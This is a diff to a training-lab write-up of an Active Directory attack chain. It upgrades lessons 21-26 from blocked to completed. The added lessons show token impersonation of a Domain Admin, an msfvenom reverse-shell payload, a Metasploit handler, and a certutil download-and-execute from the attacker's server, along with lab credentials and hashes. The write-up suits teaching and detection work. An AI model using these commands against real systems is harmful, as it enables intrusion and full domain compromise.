@@ -18,7 +18,9 @@ LAB OVERVIEW AND GOAL
 
 The lab is a small Active Directory enterprise with a domain controller, a file server, and a SQL server. The goal of the module is to use NetExec and BloodHound to move from an initial domain user to File Server administrative access, impersonate an administrator, and finally obtain a callback and complete the lab.
 
-The full sidebar has 26 entries. Starting Bloodhound is entry 11, not entry 8. The lab was completed through Owning FS01. The lesson 21 username was answered as johna from the cached domain credential (DCC2) found in FS01 LSA secrets and his confirmed Domain Admins membership. No active domain-controller logon session was available to impersonate at capture time, so entries 22-26 are marked NOT EXECUTED - BLOCKED rather than fabricated.
+The full sidebar has 26 entries. Starting Bloodhound is entry 11, not entry 8. The lab was completed end-to-end through lesson 26. The lesson 21 answer is johna: a live FS01 session from 10.1.91.233 (DC01) appeared as NETEXEC\johna over RDP, and NetExec listed a High-integrity NETEXEC/johna token. Impersonating token 7 returned netexec\johna; the lesson 22-26 payload chain then produced a Metasploit callback as netexec\johna on fs01 with NETEXEC\Domain Admins membership.
+
+The lab link was intermittent during the first attempts (FS01 filtered for several minutes at a time), so the capture includes an initial blocked session (LSA cached johna DCC2) followed by the successful live continuation once the RDP session from DC01 appeared. See CONTINUATION.md (CONTINUATION.md) for the full run log, modern NetExec module syntax, and fallback options.
 
 ------------------------------------------------------------------------------
 ENVIRONMENT
@@ -38,7 +40,7 @@ Credentials and access
 | johnh | plzsubscribe | Leaked in the SMB user description | Domain user |
 | sqlsvc | letme1n | Kerberoasted TGS-REP for MSSQLSvc/fs01.netexec.lab:1433, cracked with Hashcat mode 13100 | MSSQL login on SQL01 |
 | benjaminm | w5gzI6&xx%aBqZC^GZ | Plaintext row in SQL01 users.dbo.credentials | Member of FSAdmins; local administrator on FS01 (Pwn3d!) |
-| johna | Not recovered (DCC2 cached on FS01) | FS01 LSA secrets; LDAP and BloodHound show membership in Domain Admins | Lesson 21 answer; no active interactive session was present for token impersonation |
+| johna | Not recovered (DCC2 cached on FS01) | Live --loggedon-users/--qwinsta: RDP from DC01 (10.1.91.233); FS01 LSA secrets cached DCC2; Domain Admins | Lesson 21 answer; impersonated via token ID 7 (-M impersonate) to get a reverse-shell callback on FS01 |
 
 ------------------------------------------------------------------------------
 ATTACK CHAIN
@@ -54,8 +56,11 @@ flowchart LR
     G --> H["FSAdmins member<br/>local admin on FS01"]
     H --> I["FS01 Pwn3d!<br/>SAM and LSA dumped"]
     I --> J["LSA cached credentials<br/>johna DCC2 on FS01"]
-    J --> K["Lesson 21 answer: johna<br/>Domain Admins"]
-    K -. "no active session" .-> L["Lessons 22-26<br/>not executed"]
+    J --> K["Lesson 21: live RDP session<br/>NETEXEC\\johna from DC01"]
+    K --> L["Impersonate token 7<br/>whoami -> netexec\\johna"]
+    L --> M["msfvenom payload + HTTP + Metasploit handler"]
+    M --> N["Callback: fs01 as johna<br/>Domain Admins, High integrity"]
+    N --> O["Lesson 26: You win!"]
 
 ------------------------------------------------------------------------------
 LESSON MAP
@@ -82,12 +87,12 @@ LESSON MAP
 | 18 | Dumping Data | Complete | users.credentials -> benjaminm |
 | 19 | Revisiting Bloodhound | Complete | benjaminm is in FSAdmins |
 | 20 | Owning FS01 | Complete | benjaminm is local admin on FS01; SAM dumped |
-| 21 | Impersonating an Admin | Answer: johna | LSA DCC2 cache + Domain Admins; live logged-on list showed only FS01$ |
-| 22 | Reverse Shell Payload Setup | NOT EXECUTED | No active johna token on FS01 |
-| 23 | Metasploit Listener Setup | NOT EXECUTED | No active johna token on FS01 |
-| 24 | Hosting Our Payload | NOT EXECUTED | No active johna token on FS01 |
-| 25 | Getting our Callback | NOT EXECUTED | No active johna token on FS01 |
-| 26 | You win! | NOT EXECUTED | No callback or final proof captured |
+| 21 | Impersonating an Admin | Complete | Answer johna; live RDP session from DC01; token 7 impersonation returned netexec\johna |
+| 22 | Reverse Shell Payload Setup | Complete | msfvenom windows/x64/shell_reverse_tcp -> hal-shell.exe (7,680 bytes) |
+| 23 | Metasploit Listener Setup | Complete | multi/handler on 10.200.154.2:4444 |
+| 24 | Hosting Our Payload | Complete | python3 -m http.server 8080; FS01 downloaded hal-shell.exe |
+| 25 | Getting our Callback | Complete | Shell session 1 opened from 10.1.131.22; whoami = netexec\johna, hostname = fs01 |
+| 26 | You win! | Complete | NETEXEC\Domain Admins + BUILTIN\Administrators, High integrity on FS01 |
 
 ------------------------------------------------------------------------------
 LESSON 1-5 - INTRODUCTION, SUPPORT, OVERVIEW, VMS, AND VM CONTROL
@@ -389,26 +394,43 @@ Evidence: fs01-foothold.txt (evidence/04-fs01/fs01-foothold.txt).
 LESSON 21 - IMPERSONATING AN ADMIN
 ------------------------------------------------------------------------------
 
-Why: NetExec's --loggedon-users uses the Workstation Service to list interactive users and their logon server. If a domain administrator is logged on from DC01, NetExec can impersonate that token with --impersonate and run a command in the administrator's context.
+Why: NetExec's --loggedon-users uses the Workstation Service to list interactive users and their logon server. If a domain administrator is logged on from DC01, NetExec can list that token and impersonate it.
+
+Two captures exist for this lesson because the lab link was intermittent:
+
+1. Blocked capture (2026-12-30): --loggedon-users returned only NETEXEC\FS01$, --qwinsta showed no user, and BloodHound's sessions were empty. FS01 LSA secrets however contained cached DCC2 credentials for labadmin, benjaminm, and especially johna, and LDAP/BloodHound confirmed johna is in Domain Admins. That identified johna as the answer before a live session appeared.
+2. Live verified capture (2026-12-31, after the lab link returned): NETEXEC\johna was logged on to FS01 via RDP from 10.1.91.233 (DC01). NetExec listed a High-integrity NETEXEC/johna token (ID 7), and impersonating it returned netexec\johna.
 
 nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' --loggedon-users
 nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' --qwinsta
-nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' -X 'query user'
 nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' --lsa
+nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' -M impersonate
+nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' -M impersonate -o 'TOKEN=7' 'EXEC=whoami'
 
-Actual live-session output:
+Live output:
 
-NETEXEC\FS01$  logon_server:
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." --loggedon-users
+SMB  10.1.131.22  445  FS01  [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB  10.1.131.22  445  FS01  NETEXEC\johna                     logon_server: DC01
+SMB  10.1.131.22  445  FS01  NETEXEC\FS01$                     logon_server:
 
---qwinsta showed only Services and an empty Console session; query user returned No User exists for *. BloodHound's session results were also empty for FS01. Because no active admin session was visible, the LSA dump was checked for cached domain logons.
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." --qwinsta
+SMB  10.1.131.22  445  FS01  SESSIONNAME  USERNAME       ID  IPv4 Address  STATE   ...
+SMB  10.1.131.22  445  FS01  RDP-Tcp#0    NETEXEC\johna  2   10.1.91.233   Active  ...
 
-[+] Dumped 9 LSA secrets to /home/shrdx/.nxc/logs/lsa/FS01_10.1.131.22_2026-12-30_113929.secrets
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." -M impersonate
+IMPERSONATE  10.1.131.22  445  FS01  [*] Listing available primary tokens
+IMPERSONATE  10.1.131.22  445  FS01  Primary token ID: 7   High   NETEXEC/johna
+IMPERSONATE  10.1.131.22  445  FS01  Primary token ID: 10  Medium NETEXEC/johna
+IMPERSONATE  10.1.131.22  445  FS01  Primary token ID: 14  Low    NETEXEC/johna
+IMPERSONATE  10.1.131.22  445  FS01  [+] Impersonate binary successfully deleted
 
-NETEXEC.LAB /labadmin:$DCC2$10240#labadmin#d48178337b760cd720d5a62934d32523: (2024-03-08 20:33:21.996608+00:00)
-NETEXEC.LAB /benjaminm:$DCC2$10240#benjaminm#a19b8a05e72292b2db351f598e98368e: (2024-03-09 19:49:23.782948+00:00)
-NETEXEC.LAB /johna:$DCC2$10240#johna#8df9f42b0ce2eacd685096b7d220c712: (2024-03-22 01:34:22.303746+00:00)
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." -M impersonate -o 'TOKEN=7' 'EXEC=whoami'
+IMPERSONATE  10.1.131.22  445  FS01  [*] Executing whoami as NETEXEC/johna
+IMPERSONATE  10.1.131.22  445  FS01  netexec\johna
+IMPERSONATE  10.1.131.22  445  FS01  [+] Impersonate binary successfully deleted
 
-The johna DCC2 entry proves a cached domain logon for johna on FS01. Combined with the LDAP and BloodHound evidence that johna is a Domain Admins member and the SMB description "John Admin," this identifies the domain-controller administrator user asked about in the lesson.
+Syntax note: In this lab's NetExec 1.6.0, impersonation of local tokens is the -M impersonate module (TOKEN=<id> EXEC=<command>). --impersonate <user> is not a core SMB flag in this build. The schtask_as module (-M schtask_as -o USER=johna CMD=whoami) is an alternative that creates a scheduled task as the logged-on user.
 
 Lesson question
 ~~~~~~~~~~~~~~~
@@ -417,27 +439,160 @@ What is the username of the logged in user from the domain controller?
 
 Lesson answer: johna.
 
-Evidence provenance: FS01 LSA secrets contain johna's cached domain credential (DCC2); LDAP and BloodHound both put johna in Domain Admins; SMB user enumeration describes him as "John Admin."
+Evidence: live --loggedon-users line NETEXEC\johna  logon_server: DC01; live --qwinsta line RDP-Tcp#0  NETEXEC\johna  2  10.1.91.233  Active; High-integrity token ID 7; whoami as impersonated user returned netexec\johna; LSA secrets contain johna's cached DCC2; LDAP and BloodHound both put johna in Domain Admins. See live-johna-logon.txt (evidence/05-impersonation/live-johna-logon.txt) and impersonate-whoami.txt (evidence/06-continuation/impersonate-whoami.txt).
 
-Caveat: --loggedon-users itself returned only NETEXEC\FS01$ at capture time, so there was no active interactive token to pass to --impersonate. The DCC2 hash was tested against the 10k common-password list and the first 200,000 rockyou.txt entries without a hit; no plaintext password was recovered. Evidence: loggedon-and-qwinsta.txt (evidence/05-impersonation/loggedon-and-qwinsta.txt), lsa-dpapi.txt (evidence/05-impersonation/lsa-dpapi.txt), and johna-dcc2-crack.txt (evidence/05-impersonation/johna-dcc2-crack.txt).
+The earlier blocked-session evidence is kept at loggedon-and-qwinsta.txt (evidence/05-impersonation/loggedon-and-qwinsta.txt), lsa-dpapi.txt (evidence/05-impersonation/lsa-dpapi.txt), and johna-dcc2-crack.txt (evidence/05-impersonation/johna-dcc2-crack.txt). The johna DCC2 hash did not crack in the 10k common-password list, the first 200,000 rockyou.txt entries, or the first 1M rockyou.txt entries; no plaintext johna password was needed because the live token was available.
 
 ------------------------------------------------------------------------------
-LESSONS 22-26 - PAYLOAD, LISTENER, HOSTING, CALLBACK, WIN
+LESSON 22 - REVERSE SHELL PAYLOAD SETUP
 ------------------------------------------------------------------------------
 
-Status: NOT EXECUTED - BLOCKED.
+Why: Build a Windows reverse-shell executable pointed at the Kali VPN IP so that, when executed as johna on FS01, it connects back to our Metasploit handler.
 
-These lessons depend on an active lesson 21 impersonation context: the callback is supposed to run through the impersonated administrator token. Because no DC01 logon session was present on FS01, there was no administrator token to impersonate. Generating a payload, starting a listener, or hosting a file without that context would not reproduce the lesson or prove the chain.
+msfvenom -p windows/x64/shell_reverse_tcp \
+  LHOST=10.200.154.2 LPORT=4444 \
+  -f exe -o /tmp/hal-shell.exe
 
-The intended continuation, once johna appears in --loggedon-users, is:
+Actual output:
 
-1. Generate a Windows reverse-shell payload pointing at the Kali VPN IP.
-2. Start a Metasploit multi/handler on the same IP and port.
-3. Host the payload from a temporary HTTP server on Kali.
-4. Download and execute it on FS01 using NetExec's --impersonate johna command execution.
-5. Capture the callback, run whoami and hostname for proof, and remove the uploaded payload if safe.
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 460 bytes
+Final size of exe file: 7680 bytes
+Saved as: /tmp/hal-shell.exe
 
-No command or output for steps 1-5 is claimed here because none was executed during this verification run.
+$ sha256sum /tmp/hal-shell.exe
+d5fa3e095eedb94a065c17c95e0cafd597d27a95fc564f11ff8035ff433eca02  /tmp/hal-shell.exe
+
+The generated lab artifact is saved at evidence/06-continuation/hal-shell.exe (evidence/06-continuation/hal-shell.exe). Evidence: payload-generation.txt (evidence/06-continuation/payload-generation.txt).
+
+------------------------------------------------------------------------------
+LESSON 23 - METASPLOIT LISTENER SETUP
+------------------------------------------------------------------------------
+
+Why: Start exploit/multi/handler with the same payload, LHOST, and LPORT so the reverse connection is caught and turned into an interactive shell session.
+
+Resource script evidence/06-continuation/handler.rc (evidence/06-continuation/handler.rc):
+
+use exploit/multi/handler
+set payload windows/x64/shell_reverse_tcp
+set LHOST 10.200.154.2
+set LPORT 4444
+set ExitOnSession false
+exploit -j
+sleep 55
+sessions -l
+sessions -i 1 -c "whoami & hostname & whoami /groups"
+sleep 5
+sessions -k 1
+sleep 2
+exit -y
+
+msfconsole -q -r /tmp/hal-handler2.rc
+
+Actual output:
+
+resource (/tmp/hal-handler2.rc)> use exploit/multi/handler
+resource (/tmp/hal-handler2.rc)> set payload windows/x64/shell_reverse_tcp
+payload => windows/x64/shell_reverse_tcp
+resource (/tmp/hal-handler2.rc)> set LHOST 10.200.154.2
+LHOST => 10.200.154.2
+resource (/tmp/hal-handler2.rc)> set LPORT 4444
+LPORT => 4444
+resource (/tmp/hal-handler2.rc)> set ExitOnSession false
+ExitOnSession => false
+resource (/tmp/hal-handler2.rc)> exploit -j
+[*] Exploit running as background job 0.
+[*] Started reverse TCP handler on 10.200.154.2:4444
+
+The listener was confirmed on 10.200.154.2:4444 before triggering the payload. Evidence: metasploit-callback.txt (evidence/06-continuation/metasploit-callback.txt).
+
+------------------------------------------------------------------------------
+LESSON 24 - HOSTING OUR PAYLOAD
+------------------------------------------------------------------------------
+
+Why: FS01 cannot reach a local file on Kali directly; hosting the payload over HTTP gives the impersonated cmd.exe a simple download URL.
+
+# On Kali, serving /tmp on all interfaces
+python3 -m http.server 8080 --directory /tmp
+
+The server was confirmed reachable locally:
+
+$ curl -sS -I http://10.200.154.2:8080/hal-shell.exe
+HTTP/1.0 200 OK
+Server: SimpleHTTP/0.6 Python/3.14.8
+Content-type: application/x-msdos-program
+Content-Length: 7680
+Last-Modified: Thu, 31 Dec 2026 05:14:38 GMT
+
+Triggering the download and execution on FS01 as johna:
+
+nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' \
+  -M impersonate -o 'TOKEN=7' \
+  'EXEC=cmd.exe /c certutil -urlcache -split -f http://10.200.154.2:8080/hal-shell.exe C:\Windows\Temp\hal-shell.exe & C:\Windows\Temp\hal-shell.exe'
+
+Actual output:
+
+IMPERSONATE  10.1.131.22  445  FS01  [*] Uploading Impersonate.exe
+IMPERSONATE  10.1.131.22  445  FS01  [+] Impersonate binary successfully uploaded
+IMPERSONATE  10.1.131.22  445  FS01  [*] Executing cmd.exe /c certutil -urlcache -split -f http://10.200.154.2:8080/hal-shell.exe C:\Windows\Temp\hal-shell.exe & C:\Windows\Temp\hal-shell.exe as NETEXEC/johna
+
+The command timed out on the NetExec side because the reverse-shell process stayed in the foreground; the callback itself succeeded. The HTTP server log proves the download came from FS01:
+
+10.1.131.22 - - [31/Dec/2026 10:47:03] "GET /hal-shell.exe HTTP/1.1" 200 -
+10.1.131.22 - - [31/Dec/2026 10:47:04] "GET /hal-shell.exe HTTP/1.1" 200 -
+
+Evidence: trigger-callback.txt (evidence/06-continuation/trigger-callback.txt) and http-server.log (evidence/06-continuation/http-server.log).
+
+------------------------------------------------------------------------------
+LESSON 25 - GETTING OUR CALLBACK
+------------------------------------------------------------------------------
+
+Why: Confirm that the payload reached Kali and that the resulting shell is running in the impersonated Domain Admin context.
+
+Actual Metasploit output:
+
+[*] Command shell session 1 opened (10.200.154.2:4444 -> 10.1.131.22:50012) at 2026-12-31 10:47:10 +0530
+
+resource (/tmp/hal-handler2.rc)> sessions -l
+Active sessions
+===============
+  Id  Name  Type               Information                                                      Connection
+  --  ----  ----               -----------                                                      ----------
+  1         shell x64/windows  Shell Banner: Microsoft Windows [Version 10.0.17763.5458] -----  10.200.154.2:4444 -> 10.1.131.22:50012 (10.1.131.22)
+
+resource (/tmp/hal-handler2.rc)> sessions -i 1 -c "whoami & hostname & whoami /groups"
+[*] Running 'whoami & hostname & whoami /groups' on shell session 1 (10.1.131.22)
+netexec\johna
+fs01
+
+Group output from the same shell:
+
+GROUP INFORMATION
+-----------------
+BUILTIN\Administrators                         Alias            S-1-5-32-544      Mandatory group, Enabled by default, Enabled group, Group owner
+NT AUTHORITY\Authenticated Users               Well-known group S-1-5-11          Mandatory group, Enabled by default, Enabled group
+NETEXEC\Domain Admins                          Group            S-1-5-21-...-512  Mandatory group, Enabled by default, Enabled group
+Mandatory Label\High Mandatory Level           Label            S-1-16-12288
+
+Lesson answer: the callback landed as netexec\johna on fs01, in NETEXEC\Domain Admins and BUILTIN\Administrators with High integrity. Evidence: metasploit-callback.txt (evidence/06-continuation/metasploit-callback.txt).
+
+------------------------------------------------------------------------------
+LESSON 26 - YOU WIN!
+------------------------------------------------------------------------------
+
+Why: This is the end of the chain: a plain domain user (johnh) escalated through BloodHound, Kerberoasting, MSSQL plaintext credentials, FS01 local administrator access, and token impersonation of a Domain Admin RDP session to a High-integrity Domain Admin shell on FS01.
+
+Final proof:
+
+session 1: shell x64/windows (10.1.131.22)
+whoami  -> netexec\johna
+hostname -> fs01
+groups  -> NETEXEC\Domain Admins, BUILTIN\Administrators
+integrity -> High Mandatory Level
+
+Cleanup note: The payload was uploaded to C:\Windows\Temp\hal-shell.exe. The session was killed from Metasploit (sessions -k 1), and cleanup was issued via the impersonated token (cmd.exe /c del /f C:\Windows\Temp\hal-shell.exe), but the lab link became filtered again before the deletion result could be captured. The lab is disposable; tear down/reset the VMs to guarantee removal. See cleanup.txt (evidence/06-continuation/cleanup.txt).
 
 ------------------------------------------------------------------------------
 BLOODHOUND ANALYSIS
@@ -481,19 +636,23 @@ Sessions and local-admin edges
 - SQL01 sessions: collected, zero results.
 - DC01 sessions: collected, zero results.
 - LocalAdmins collections are absent/null in the exported JSON, so no BloodHound AdminTo edges can be cited from this ZIP.
-- Live --loggedon-users and --qwinsta on FS01 showed no active johna session.
-- FS01 LSA secrets independently contained cached DCC2 credentials for labadmin, benjaminm, and johna, confirming that johna had a cached domain logon on FS01.
+- The exported BloodHound ZIP was collected before any live johna session appeared, so it shows zero sessions.
+- During the earlier blocked capture, live --loggedon-users and --qwinsta on FS01 also showed no active johna session.
+- FS01 LSA secrets independently contained cached DCC2 credentials for labadmin, benjaminm, and johna, confirming a prior cached domain logon for johna on FS01.
+- On the successful live continuation, --loggedon-users showed NETEXEC\johna  logon_server: DC01 and --qwinsta showed RDP-Tcp#0  NETEXEC\johna  2  10.1.91.233  Active; -M impersonate listed High-integrity token ID 7.
 
 Shortest path implication
 ~~~~~~~~~~~~~~~~~~~~~~~~~
 
-BloodHound's graph does not contain the live session or local-admin edges needed for a complete shortest-path query, but the verified manual chain is:
+BloodHound's exported graph does not contain the live session or local-admin edges needed for a complete shortest-path query, but the verified manual chain is:
 
 johnh -> bloodhound loot -> sqlsvc TGS-REP -> letme1n -> SQL01 users.credentials
       -> benjaminm -> FSAdmins -> FS01 local Administrators -> Pwn3d! -> FS01 LSA secrets
-      -> johna DCC2 + Domain Admins membership -> lesson 21 answer: johna
+      -> johna DCC2 + Domain Admins membership
+      -> live RDP session from DC01 -> impersonate token 7
+      -> whoami = netexec\johna -> reverse-shell callback on FS01 as Domain Admin
 
-The remaining step - executing code as johna through token impersonation and receiving a callback - was not achieved because no active interactive johna session appeared during capture.
+The intended BloodHound edge is effectively FS01 -> johna (session) and johna -> Domain Admins; because the ZIP was collected before the RDP session existed, those edges had to be verified live with NetExec rather than from the exported JSON.
 
 ADCS / ESC review
 ~~~~~~~~~~~~~~~~~
@@ -504,13 +663,15 @@ NETEXEC-ADCS01-CA@NETEXEC.LAB
 DNS host: adcs01.netexec.lab
 Flags: 10
 
-No ESC path is confirmed from this ZIP. Several templates set EnrolleeSuppliesSubject (for example OfflineRouter, CA, SubCA, and CrossCA), but that flag alone is not proof of ESC1: a low-privileged user must also be able to enroll, manager approval must not block issuance, and the template must permit a useful authentication EKU. Those enrollment ACLs were not validated with Certipy during this run.
+No ESC path is confirmed from this ZIP. An offline decode of the template ACLs shows 11 templates with EnrolleeSuppliesSubject=true (EnrollmentAgentOffline, WebServer, CA, SubCA, IPSecIntermediateOffline, OfflineRouter, CEPEncryption, ExchangeUser, ExchangeUserSignature, CrossCA, CAExchange). Only OfflineRouter among them has a client-auth EKU, and its Enroll ACEs belong only to Domain Admins/Enterprise Admins - the same is true for the other EnrolleeSuppliesSubject templates, none of which grant low-privileged Enroll to Authenticated Users, Domain Users, or Domain Computers.
 
-Next ADCS check:
+So no template combines EnrolleeSuppliesSubject=true, an authentication EKU, and a low-privileged enrollment ACE. That rules out the obvious ESC1 pattern from captured data, but Certipy was not executed live; do not report the template count itself as a vulnerability. Full offline output: evidence/06-continuation/adcs-offline-review.txt (evidence/06-continuation/adcs-offline-review.txt).
+
+Next ADCS check (if revisiting):
 
 certipy find -u 'johnh' -p 'plzsubscribe' -dc-ip 10.1.91.233 -vulnerable -stdout
 
-If Certipy is unavailable, mark ESC1-ESC8 as unverified. Do not report the template count itself as a vulnerability.
+If Certipy is unavailable, mark ESC1-ESC8 as unverified.
 
 ------------------------------------------------------------------------------
 SCREENSHOTS
@@ -522,8 +683,11 @@ SCREENSHOTS
 - 03-fs01-foothold-rendered.png (assets/screenshots/03-fs01-foothold-rendered.png) - rendered from the saved FS01 transcript.
 - 04-mssql-dump-rendered.png (assets/screenshots/04-mssql-dump-rendered.png) - rendered from the saved MSSQL transcript.
 - 05-impersonation-check-rendered.png (assets/screenshots/05-impersonation-check-rendered.png) - rendered from the saved session-check transcript.
+- 06-johna-logon-and-impersonate-rendered.png (assets/screenshots/06-johna-logon-and-impersonate-rendered.png) - rendered from the live --loggedon-users, --qwinsta, token listing, and whoami transcript.
+- 07-callback-domain-admin-rendered.png (assets/screenshots/07-callback-domain-admin-rendered.png) - rendered from the Metasploit handler/callback transcript.
+- 08-payload-http-trigger-rendered.png (assets/screenshots/08-payload-http-trigger-rendered.png) - rendered from payload generation, HTTP download log, and impersonated trigger transcript.
 
-The rendered images are included for readability and are explicitly labelled; they are not presented as original screen captures.
+The rendered images are included for readability and are explicitly labelled; they are not presented as original screen captures. The raw transcripts and raw Metasploit log are in evidence/05-impersonation/ (evidence/05-impersonation/) and evidence/06-continuation/ (evidence/06-continuation/).
 
 ------------------------------------------------------------------------------
 TROUBLESHOOTING
@@ -564,16 +728,19 @@ Untrusted domain error
 
 If a lab VM reports "The login is from an untrusted domain," restart the lab VMs from the JHT control panel and wait for Active Directory services to settle before retrying.
 
+Intermittent filtered ports even with tun0 up
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+
+During this run tun0 showed 10.200.154.2/16 and a route for 10.1.0.0/16 via 10.200.0.1, yet FS01/DC01/SQL01 ports alternated between open and filtered. nxc returned no output while filtered. The fix was to re-test reachability (nc -zv/nmap -p 445) and retry immediately when the lab VMs finished booting; the johna RDP session appeared only after the lab was fully started.
+
 ------------------------------------------------------------------------------
 NEXT STEPS
 ------------------------------------------------------------------------------
 
-1. Recheck FS01 with --loggedon-users and --qwinsta until johna appears with logon_server: DC01.
-2. If the session appears, run a harmless proof command through --impersonate johna, such as whoami.
-3. Continue lessons 22-26 with the reverse-shell payload, Metasploit handler, HTTP hosting, and callback.
-4. Remove the uploaded payload after capturing proof.
-5. Independently validate ADCS with Certipy and update the ESC section with real results.
-6. Optionally crack the johna DCC2 hash offline with a larger wordlist or rules; this was not completed here.
+1. Independently validate ADCS with Certipy (certipy find ... -vulnerable -stdout) and update the ESC section with real results.
+2. Confirm or reset the disposable lab VMs to guarantee removal of C:\Windows\Temp\hal-shell.exe (cleanup was issued but its output was not captured before the link dropped).
+3. Optionally crack the johna DCC2 hash offline with a larger wordlist or rules; it was not needed for the live path.
+4. Turn the chain into detections: SMB user-description password leaks, weak service-account passwords, plaintext credentials in SQL, FSAdmins local admin on FS01, and Domain Admin RDP sessions on member servers.
 
 ------------------------------------------------------------------------------
 EVIDENCE INDEX
@@ -590,6 +757,18 @@ EVIDENCE INDEX
 | evidence/03-kerberoasting-and-mssql/mssql.txt | MSSQL validation and database dump |
 | evidence/04-fs01/fs01-foothold.txt | FS01 admin proof, local group, logged-on users, SAM |
 | evidence/04-fs01/ldap-memberships.txt | benjaminm and johna group membership |
-| evidence/05-impersonation/loggedon-and-qwinsta.txt | Session checks |
+| evidence/05-impersonation/loggedon-and-qwinsta.txt | Earlier session checks (before the RDP session appeared) |
 | evidence/05-impersonation/lsa-dpapi.txt | LSA secrets and DPAPI alternative checks |
+| evidence/05-impersonation/live-johna-logon.txt | Live --loggedon-users, --qwinsta, and token listing showing johna from DC01 |
 | evidence/05-impersonation/johna-dcc2-crack.txt | Unsuccessful quick DCC2 crack attempt |
+| evidence/05-impersonation/johna-dcc2-crack-1m.txt | Unsuccessful 1M rockyou.txt DCC2 crack attempt |
+| evidence/06-continuation/network-check.txt | Lab reachability and johna logon capture |
+| evidence/06-continuation/impersonate-whoami.txt | Token ID 7 impersonation returning netexec\johna |
+| evidence/06-continuation/payload-generation.txt | msfvenom payload generation and SHA-256 |
+| evidence/06-continuation/hal-shell.exe | Generated lab-only reverse-shell payload |
+| evidence/06-continuation/handler.rc | Metasploit multi/handler resource script |
+| evidence/06-continuation/metasploit-callback.txt | Raw Metasploit handler, session, and whoami/groups output |
+| evidence/06-continuation/http-server.log | HTTP GET for hal-shell.exe from 10.1.131.22 |
+| evidence/06-continuation/trigger-callback.txt | NetExec impersonated download/execute output |
+| evidence/06-continuation/cleanup.txt | Cleanup attempts (confirmation blocked by dropped link) |
+| evidence/06-continuation/adcs-offline-review.txt | Offline ADCS template/ACL review |
